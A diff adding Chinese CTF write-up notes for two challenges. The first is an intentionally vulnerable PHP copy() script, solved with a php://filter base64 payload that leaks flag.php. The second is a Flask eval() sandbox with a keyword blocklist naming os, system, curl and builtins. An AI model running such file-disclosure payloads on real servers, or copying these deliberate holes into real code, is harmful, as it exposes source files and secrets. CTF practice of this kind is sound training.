+这里我们可以通过直接获取class的名字来进行强比较
+这里也是恰好，class的名字就是admin
+## 459
+```php
+<?php  
+  
+/*  
+# -*- coding: utf-8 -*-  
+# @Author: h1xa  
+# @Date:   2021-02-06 01:58:32  
+# @Last Modified by:   h1xa  
+# @Last Modified time: 2021-02-06 13:25:16  
+# @email: h1xa@ctfer.com  
+# @link: https://ctfer.com  
+  
+*/  
+  
+highlight_file(__FILE__);  
+error_reporting(0);  
+include('flag.php');  
+  
+  
+$u=$_GET['u'];  
+$p=$_GET['p'];  
+  
+if(isset($u)&&isset($p)){    copy($u, $p.'.php');  
+}
+```
+因为要在新的文件里显示，所以需要写成另一种编码的形式，不然明文是看不见php的flag的
+但是这个u可以写成`php://filter/read=convert.base64-encode/resource=flag.php`的形式，使用伪协议可以写进去
+最后直接复制到另一个文件，然后打开另一个文件直接看就行
+## 460
+```python
+from flask import Flask
+from flask import request
+import re
+import sys 
+from func_timeout import func_set_timeout
+import time
+import func_timeout
+import random
+
+sys.modules['os']=None
+sys.modules['imp']=None
+sys.modules['subprocess']=None
+sys.modules['socket']=None
+sys.modules['timeit']=None
+sys.modules['platform']=None
+sys.modules['sys']=None
+
+app = Flask(__name__)
+sys.modules['importlib']=None
+del sys
+
+@func_set_timeout(0.7)
+def run(s):
+    time.sleep(randmon.random())
+    return eval(s)
+
+def Q2B(uchar):
+    inside_code = ord(uchar)
+    if inside_code == 0x3000:
+        inside_code = 0x0020
+    else:
+        inside_code -= 0xfee0
+    if inside_code < 0x0020 or inside_code > 0x7e: 
+        return uchar
+    return chr(inside_code)
+
+def stringQ2B(ustring):
+    return "".join([Q2B(uchar) for uchar in ustring])
+
+
+@app.route('/',methods=['POST', 'GET'])
+def app_index():
+    if request.method == 'POST':
+        code = request.form['code']
+        if code:
+            code = stringQ2B(code)
+            if '\\u' in code:
+                return 'hacker?'
+            if '\\x' in code:
+                return 'hacker?'
+            reg = re.compile(r'os|open|system|read|eval|builtins|curl|_|getattr|{|\'|"|\+|[0-9]|request|len')
+            if reg.search(code)==None:
+                try:
+                    s=run(code)
+                    return s
+                except func_timeout.exceptions.FunctionTimedOut:
+                    return exec('1')
+    return 'where is flag?<!-- /?code -->'
+
+if __name__=="__main__":
+    app.run(host='0.0.0.0',port=8080)
+
 ```
